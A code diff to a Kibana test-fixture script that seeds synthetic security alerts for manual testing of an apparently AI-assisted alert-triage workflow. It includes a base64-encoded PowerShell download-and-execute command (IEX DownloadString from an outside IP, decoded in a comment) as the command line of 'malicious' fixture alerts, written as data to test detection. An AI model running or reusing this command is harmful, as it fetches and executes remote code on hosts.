@@ -30,9 +30,14 @@
  *   --es      Elasticsearch base URL (default: http://localhost:9200)
  *   --space   Kibana space id (default: default)
  *   --clean   Delete what this script wrote instead of seeding
- *   --ui      Write alerts only, for a manual test through the UI: first | matching | mixed (see UI mode)
+ *   --ui      Write alerts only, for a manual test through the UI: first | matching | mixed |
+ *             malicious | new-signer | acme-investigated (see UI mode), trust-first |
+ *             trust-first-u | trust-second | trust-malicious | trust-near-misses (see
+ *             trustPhases), or second-worker-closed | second-worker-open | second-worker-attack
+ *             (see secondWorkerPhases), or signin-history | signin-next | signin-next-2 |
+ *             signin-next-matching | signin-after-reopen (see investigationApproachPhases)
  *
- * UI mode (`--ui first|matching|mixed`) writes alerts only, with no decision, for a manual test that
+ * UI mode (`--ui <phase>`) writes alerts only, with no decision, for a manual test that
  * goes through the UI: a real model analyses the alerts, an analyst approves the proposal, and the
  * approval stores the decision. Run the three phases in order, and run an Alert Triage sweep (run the
  * `system-security-floor-alert-triage-default` workflow) between them:
@@ -43,6 +48,13 @@
  *             executable with another signer, the same executable started by another parent, a
  *             high severity alert of pattern U, the same pattern in another rule, and another
  *             executable
+ *   malicious  1 low alert of pattern U whose command line downloads and runs a script: an
+ *             approval of U covers it, and it is an attack
+ *   new-signer 6 low alerts of the updater signed under a new vendor subject: benign, and no
+ *             longer pattern U
+ *   acme-investigated  3 low alerts of pattern U and 1 replaced binary (the updater's path,
+ *             parent and command line, an untrusted signer), for an analyst to investigate by
+ *             checking the code signature
  *
  * Local stacks only: it uses the development login (`ES_USERNAME` / `ES_PASSWORD`, default
  * elastic / changeme).
@@ -85,6 +97,11 @@ const UI_OTHER_RULE = {
   ruleUuid: '7c1f0c9e-5a3b-4f6e-9a21-0000000b0002',
   ruleName: 'Triage UI test: vendor updater runs (copy)',
 };
+// The sign-in rule of investigationApproachPhases, so --clean removes its decisions too.
+const SIGNIN_RULE = {
+  ruleUuid: '7c1f0c9e-5a3b-4f6e-9a21-0000000b0004',
+  ruleName: 'Sign-in from an unusual country',
+};
 
 const RISK_SCORES = { low: 21, medium: 47, high: 73 };
 const PATTERNS = {
@@ -119,26 +136,33 @@ const alertDocument = ({
   severity,
   ruleUuid = RULE_UUID,
   ruleName = RULE_NAME,
+  ruleId = 'triage-decisions-fixture',
   timestamp = new Date(),
   extra = {},
 }) => {
   const now = timestamp.toISOString();
   const uuid = randomUUID();
+  // An alert with no executable is about something other than a process, such as a sign-in.
+  const processFields = executable
+    ? {
+        'event.category': ['process'],
+        'event.type': ['start'],
+        'host.name': 'triage-fixture-host',
+        'host.os.type': 'windows',
+        'process.name': executable.split('\\').pop(),
+        'process.executable': executable,
+        'process.code_signature.exists': true,
+        'process.code_signature.trusted': true,
+        'process.code_signature.subject_name': subject,
+      }
+    : {};
   return {
     uuid,
     doc: {
       '@timestamp': now,
       'event.kind': 'signal',
-      'event.category': ['process'],
-      'event.type': ['start'],
-      'host.name': 'triage-fixture-host',
-      'host.os.type': 'windows',
       'user.name': 'triage-fixture-user',
-      'process.name': executable.split('\\').pop(),
-      'process.executable': executable,
-      'process.code_signature.exists': true,
-      'process.code_signature.trusted': true,
-      'process.code_signature.subject_name': subject,
+      ...processFields,
       'kibana.version': '9.5.0',
       'kibana.alert.uuid': uuid,
       'kibana.alert.status': 'active',
@@ -147,13 +171,15 @@ const alertDocument = ({
       'kibana.space_ids': [SPACE],
       'kibana.alert.severity': severity,
       'kibana.alert.risk_score': RISK_SCORES[severity],
-      'kibana.alert.reason': `${ruleName} on triage-fixture-host`,
+      'kibana.alert.reason': executable
+        ? `${ruleName} on triage-fixture-host`
+        : `${ruleName} by ${extra['user.name'] ?? 'triage-fixture-user'}`,
       'kibana.alert.depth': 1,
       'kibana.alert.start': now,
       'kibana.alert.last_detected': now,
       'kibana.alert.original_time': now,
       'kibana.alert.rule.uuid': ruleUuid,
-      'kibana.alert.rule.rule_id': 'triage-decisions-fixture',
+      'kibana.alert.rule.rule_id': ruleId,
       'kibana.alert.rule.revision': RULE_REVISION,
       'kibana.alert.rule.name': ruleName,
       'kibana.alert.rule.severity': severity,
@@ -223,7 +249,15 @@ const clean = async () => {
           filter: [{ term: { 'attributes.space_id': SPACE } }],
           should: [
             { term: { 'attributes.investigation_id': 'triage-decisions-fixture' } },
-            { terms: { 'attributes.rule_id': [UI_RULE.ruleUuid, UI_OTHER_RULE.ruleUuid] } },
+            {
+              terms: {
+                'attributes.rule_id': [
+                  UI_RULE.ruleUuid,
+                  UI_OTHER_RULE.ruleUuid,
+                  SIGNIN_RULE.ruleUuid,
+                ],
+              },
+            },
           ],
           minimum_should_match: 1,
         },
@@ -306,6 +340,9 @@ const bulk = async (index, action, rows) => {
 // ── UI mode ───────────────────────────────────────────────────────────────────
 
 const UI_UPDATER = 'C:\\Program Files\\Acme\\Updater\\acme-update.exe';
+// UTF-16LE base64 of: IEX (New-Object Net.WebClient).DownloadString('http://185.220.101.43/u.ps1')
+const MALICIOUS_ENCODED_COMMAND =
+  'SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA4ADUALgAyADIAMAAuADEAMAAxAC4ANAAzAC8AdQAuAHAAcwAxACcAKQA=';
 // Pattern U: the strict key is the rule, the executable, the signer and the parent executable.
 const uiAlert = (overrides = {}) => {
   const executable = overrides.executable ?? UI_UPDATER;
@@ -368,7 +405,367 @@ const UI_PHASES = {
       }),
     },
   ],
+  // The updater abused as in a supply-chain compromise: every condition of pattern U holds, so an
+  // approval of U covers it, but the command line downloads and runs a script.
+  malicious: [
+    {
+      label: 'pattern U, malicious command line: matches the approval, is an attack',
+      count: 1,
+      alert: uiAlert({
+        extra: {
+          'process.command_line': `"${UI_UPDATER}" --scheduled-check --post-update "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand ${MALICIOUS_ENCODED_COMMAND}"`,
+        },
+      }),
+    },
+  ],
+  // Memory demo, learning how to investigate: updater alerts an analyst investigates by checking the
+  // code signature. Three are the signed updater; one is a binary at the updater's path, with its
+  // parent and command line, that Acme did not sign: a replaced binary.
+  'acme-investigated': [
+    { label: 'pattern U, investigated by an analyst', count: 3, alert: uiAlert() },
+    {
+      label: 'replaced binary: the updater path, parent and command line, an untrusted signer',
+      count: 1,
+      alert: uiAlert({
+        subject: 'Unknown Publisher',
+        extra: { 'process.code_signature.trusted': false },
+      }),
+    },
+  ],
+  // The vendor signs with a new subject: benign runs of the updater no longer match pattern U.
+  'new-signer': [
+    {
+      label: 'pattern U with the vendor signer renamed: must not match U',
+      count: 6,
+      alert: uiAlert({ subject: 'Acme Software Ltd' }),
+    },
+  ],
+  ...trustPhases(),
+  ...secondWorkerPhases(),
+  ...investigationApproachPhases(),
 };
+
+/**
+ * Learning how to investigate: sign-ins from a country the user has not signed in from, in a rule
+ * of their own. Each is the user travelling, which only asking them settles. Copied from the
+ * AlertZero memory demo branch, with a rule id of its own.
+ *
+ *   signin-history  4 sign-ins, each by another user from another country, each the user travelling
+ *   signin-next     1 more such sign-in, and 1 with signs the history did not have: a hosting
+ *                   provider's address behind a proxy, a script's user agent, and failed sign-ins
+ *                   just before it
+ *   signin-next-2   the same two, for other users
+ *   signin-next-matching  the memory demo's next sign-in: erin's alone, like the history
+ *   signin-after-reopen   the memory demo's sign-in after a reopen: frank's alone, like the history
+ */
+function investigationApproachPhases() {
+  const SIGNIN_RULE = {
+    ruleUuid: '7c1f0c9e-5a3b-4f6e-9a21-0000000b0004',
+    ruleName: 'Sign-in from an unusual country',
+    ruleId: 'investigation-approach-probe-signin',
+  };
+  const BROWSER =
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Safari/605.1.15';
+  // A sign-in through the company identity provider from a country the user has not signed in
+  // from in 90 days. Nothing else about it is unusual: a known device, MFA passed.
+  const signinAlert = ({ user, city, country, ip, extra = {} }) => ({
+    ...SIGNIN_RULE,
+    severity: 'medium',
+    extra: {
+      'user.name': user,
+      'user.domain': 'corp.example.com',
+      'event.category': ['authentication'],
+      'event.type': ['start'],
+      'event.action': 'user_login',
+      'event.outcome': 'success',
+      'event.dataset': 'okta.system',
+      'source.ip': ip,
+      'source.geo.city_name': city,
+      'source.geo.country_name': country,
+      'user_agent.original': BROWSER,
+      'okta.authentication_context.credential_type': 'password + push MFA',
+      'okta.security_context.is_proxy': false,
+      'kibana.alert.rule.description':
+        'A user signed in from a country they have not signed in from in the last 90 days. Usual country for every user in this tenant: Netherlands.',
+      ...extra,
+    },
+  });
+  // The same rule fires, with signs none of the closed investigations had.
+  const suspiciousSignin = ({ user, ip }) =>
+    signinAlert({
+      user,
+      city: 'Lagos',
+      country: 'Nigeria',
+      ip,
+      extra: {
+        'user_agent.original': 'python-requests/2.31.0',
+        'source.as.organization.name': 'M247 Europe SRL (hosting provider)',
+        'okta.security_context.is_proxy': true,
+        'okta.authentication_context.credential_type': 'password',
+        'okta.debug_context.debug_data.failed_attempts_before_success': 14,
+      },
+    });
+  const HISTORY = [
+    { user: 'alice', city: 'Lisbon', country: 'Portugal', ip: '85.243.11.20' },
+    { user: 'bob', city: 'Tokyo', country: 'Japan', ip: '126.72.40.9' },
+    { user: 'carol', city: 'São Paulo', country: 'Brazil', ip: '177.92.15.33' },
+    { user: 'dave', city: 'Toronto', country: 'Canada', ip: '142.112.6.71' },
+  ];
+  return {
+    'signin-history': HISTORY.map((signin) => ({
+      label: `sign-in by ${signin.user} from ${signin.city}, ${signin.country}`,
+      count: 1,
+      alert: signinAlert(signin),
+    })),
+    'signin-next': [
+      {
+        label: 'sign-in by erin from Madrid, Spain',
+        count: 1,
+        alert: signinAlert({ user: 'erin', city: 'Madrid', country: 'Spain', ip: '88.27.14.201' }),
+      },
+      {
+        label: 'sign-in by grace from Lagos, Nigeria: proxy, script, failed attempts',
+        count: 1,
+        alert: suspiciousSignin({ user: 'grace', ip: '185.220.101.47' }),
+      },
+    ],
+    // Memory demo: the next sign-in like the history, alone, and one more after a reopen.
+    'signin-next-matching': [
+      {
+        label: 'sign-in by erin from Madrid, Spain',
+        count: 1,
+        alert: signinAlert({ user: 'erin', city: 'Madrid', country: 'Spain', ip: '88.27.14.201' }),
+      },
+    ],
+    'signin-after-reopen': [
+      {
+        label: 'sign-in by frank from Athens, Greece',
+        count: 1,
+        alert: signinAlert({
+          user: 'frank',
+          city: 'Athens',
+          country: 'Greece',
+          ip: '79.129.33.18',
+        }),
+      },
+    ],
+    'signin-next-2': [
+      {
+        label: 'sign-in by frank from Athens, Greece',
+        count: 1,
+        alert: signinAlert({
+          user: 'frank',
+          city: 'Athens',
+          country: 'Greece',
+          ip: '79.129.33.18',
+        }),
+      },
+      {
+        label: 'sign-in by heidi from Lagos, Nigeria: proxy, script, failed attempts',
+        count: 1,
+        alert: suspiciousSignin({ user: 'heidi', ip: '185.220.101.52' }),
+      },
+    ],
+  };
+}
+
+/**
+ * Second Worker produces and reads: a backup agent (pattern Y) that only Rule Tuning has
+ * investigated, in a rule of its own. Analysts close its first alerts by hand, with no Alert
+ * Triage approval, so no decision memory exists for it.
+ *
+ *   second-worker-closed  6 alerts of pattern Y on win-file-02, for an analyst to close as false
+ *                         positive before Rule Tuning reviews the rule
+ *   second-worker-open    3 alerts of pattern Y, 1 with another signer and 1 with another parent:
+ *                         new alerts for an Alert Triage sweep
+ *   second-worker-attack  1 alert of pattern Y on win-app-01, for a constructed Attack Discovery
+ *                         that also cites the Acme updater attack on that host
+ */
+function secondWorkerPhases() {
+  const Y_RULE = {
+    ruleUuid: '7c1f0c9e-5a3b-4f6e-9a21-0000000b0003',
+    ruleName: 'Second-Worker probe: backup agent runs',
+    ruleId: 'second-worker-probe-backup-agent',
+  };
+  const Y = {
+    executable: 'C:\\Program Files\\Hooli\\Backup\\hooli-backup.exe',
+    subject: 'Hooli Inc',
+    parent: 'C:\\Windows\\System32\\taskhostw.exe',
+    args: '--nightly --target \\\\nas-01\\backups',
+    user: 'svc-backup',
+  };
+  const HOST_IDS = {
+    'win-file-02': '0b6f2d51-7c1a-4e0e-9a51-second000001',
+    'win-app-01': '0b6f2d51-7c1a-4e0e-9a51-trust0000001',
+  };
+  const backupAlert = (host, { subject, trusted = true, parent } = {}) => {
+    const parentExecutable = parent ?? Y.parent;
+    return {
+      ...Y_RULE,
+      executable: Y.executable,
+      subject: subject ?? Y.subject,
+      severity: 'low',
+      extra: {
+        'host.name': host,
+        'host.id': HOST_IDS[host],
+        'process.code_signature.trusted': trusted,
+        'process.command_line': `"${Y.executable}" ${Y.args}`,
+        'process.parent.name': parentExecutable.split('\\').pop(),
+        'process.parent.executable': parentExecutable,
+        'user.name': Y.user,
+      },
+    };
+  };
+  return {
+    'second-worker-closed': [
+      { label: 'pattern Y on win-file-02', count: 6, alert: backupAlert('win-file-02') },
+    ],
+    'second-worker-open': [
+      { label: 'pattern Y on win-file-02', count: 3, alert: backupAlert('win-file-02') },
+      {
+        label: 'Y with another signer, untrusted: not pattern Y',
+        count: 1,
+        alert: backupAlert('win-file-02', { subject: 'Unknown Publisher', trusted: false }),
+      },
+      {
+        label: 'Y with another parent: not pattern Y',
+        count: 1,
+        alert: backupAlert('win-file-02', { parent: 'C:\\Windows\\System32\\cmd.exe' }),
+      },
+    ],
+    'second-worker-attack': [
+      { label: 'pattern Y on win-app-01', count: 1, alert: backupAlert('win-app-01') },
+    ],
+  };
+}
+
+/**
+ * Trust over many decisions: four benign updater patterns of the UI rule, on several hosts, so that
+ * one built-in user (SYSTEM) runs on more than one host. Run the phases in order, with a sweep and
+ * an approval of every proposal between them:
+ *
+ *   trust-first        U on win-app-01, V on win-db-01, W on win-file-01, X on win-web-01: every
+ *                      pattern approved once
+ *   trust-first-u      U on win-app-01 alone
+ *   trust-second       U on win-app-02 and V on win-db-01 again: a second, independent approval of
+ *                      U and V in a new investigation
+ *   trust-malicious    1 alert of pattern U on win-app-01 whose command line downloads and runs a
+ *                      script: counter-evidence against U only
+ *   trust-near-misses  for each pattern, 1 alert that matches it and 1 that differs in one
+ *                      condition. Not for a sweep: only for checking the learned queries
+ */
+function trustPhases() {
+  const PATTERNS_BY_NAME = {
+    U: {
+      executable: UI_UPDATER,
+      subject: 'Acme Corp',
+      parent: 'C:\\Windows\\System32\\services.exe',
+      args: '--scheduled-check',
+      user: 'SYSTEM',
+    },
+    V: {
+      executable: 'C:\\Program Files\\Globex\\Update\\globex-update.exe',
+      subject: 'Globex Inc',
+      parent: 'C:\\Windows\\System32\\svchost.exe',
+      args: '/silent /check',
+      user: 'SYSTEM',
+    },
+    W: {
+      executable: 'C:\\Program Files\\Initech\\Patch Agent\\initech-patch.exe',
+      subject: 'Initech LLC',
+      parent: 'C:\\Windows\\System32\\taskhostw.exe',
+      args: '--apply-approved',
+      user: 'svc-patch',
+    },
+    X: {
+      executable: 'C:\\Program Files\\Umbrella\\Agent\\umbrella-agent-update.exe',
+      subject: 'Umbrella Software',
+      parent: 'C:\\Windows\\System32\\services.exe',
+      args: '-background',
+      user: 'SYSTEM',
+    },
+  };
+  const HOST_IDS = {
+    'win-app-01': '0b6f2d51-7c1a-4e0e-9a51-trust0000001',
+    'win-app-02': '0b6f2d51-7c1a-4e0e-9a51-trust0000002',
+    'win-db-01': '0b6f2d51-7c1a-4e0e-9a51-trust0000003',
+    'win-file-01': '0b6f2d51-7c1a-4e0e-9a51-trust0000004',
+    'win-web-01': '0b6f2d51-7c1a-4e0e-9a51-trust0000005',
+  };
+  const trustAlert = (name, host, { executable, subject, parent, args, user } = {}) => {
+    const pattern = { ...PATTERNS_BY_NAME[name], ...(executable ? { executable } : {}) };
+    const parentExecutable = parent ?? pattern.parent;
+    return {
+      ...UI_RULE,
+      executable: pattern.executable,
+      subject: subject ?? pattern.subject,
+      severity: 'low',
+      extra: {
+        'host.name': host,
+        'host.id': HOST_IDS[host],
+        'process.command_line': `"${pattern.executable}" ${args ?? pattern.args}`,
+        'process.parent.name': parentExecutable.split('\\').pop(),
+        'process.parent.executable': parentExecutable,
+        'user.name': user ?? pattern.user,
+      },
+    };
+  };
+  const patternLabel = (name, host) => `pattern ${name} on ${host}`;
+  return {
+    'trust-first': [
+      { label: patternLabel('U', 'win-app-01'), count: 6, alert: trustAlert('U', 'win-app-01') },
+      { label: patternLabel('V', 'win-db-01'), count: 6, alert: trustAlert('V', 'win-db-01') },
+      { label: patternLabel('W', 'win-file-01'), count: 6, alert: trustAlert('W', 'win-file-01') },
+      { label: patternLabel('X', 'win-web-01'), count: 6, alert: trustAlert('X', 'win-web-01') },
+    ],
+    // U's first round alone, for when its trust-first alerts joined a proposal that cannot be approved.
+    'trust-first-u': [
+      { label: patternLabel('U', 'win-app-01'), count: 6, alert: trustAlert('U', 'win-app-01') },
+    ],
+    'trust-second': [
+      { label: patternLabel('U', 'win-app-02'), count: 6, alert: trustAlert('U', 'win-app-02') },
+      { label: patternLabel('V', 'win-db-01'), count: 6, alert: trustAlert('V', 'win-db-01') },
+    ],
+    'trust-malicious': [
+      {
+        label:
+          'pattern U on win-app-01, malicious command line: matches the approval, is an attack',
+        count: 1,
+        alert: trustAlert('U', 'win-app-01', {
+          args: `--scheduled-check --post-update "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand ${MALICIOUS_ENCODED_COMMAND}"`,
+        }),
+      },
+    ],
+    'trust-near-misses': [
+      { label: 'pattern U: must match', count: 1, alert: trustAlert('U', 'win-app-02') },
+      {
+        label: 'U with another signer: must not match',
+        count: 1,
+        alert: trustAlert('U', 'win-app-01', { subject: 'Unknown Publisher' }),
+      },
+      { label: 'pattern V: must match', count: 1, alert: trustAlert('V', 'win-db-01') },
+      {
+        label: 'V with another parent: must not match',
+        count: 1,
+        alert: trustAlert('V', 'win-db-01', { parent: 'C:\\Windows\\System32\\cmd.exe' }),
+      },
+      { label: 'pattern W: must match', count: 1, alert: trustAlert('W', 'win-file-01') },
+      {
+        label: 'W with another executable: must not match',
+        count: 1,
+        alert: trustAlert('W', 'win-file-01', {
+          executable: 'C:\\Program Files\\Initech\\Patch Agent\\initech-patch-helper.exe',
+        }),
+      },
+      { label: 'pattern X: must match', count: 1, alert: trustAlert('X', 'win-web-01') },
+      {
+        label: 'X with another signer: must not match',
+        count: 1,
+        alert: trustAlert('X', 'win-web-01', { subject: 'Umbrella Labs' }),
+      },
+    ],
+  };
+}
 
 const uiSeed = async () => {
   const phase = UI_PHASES[UI_PHASE];
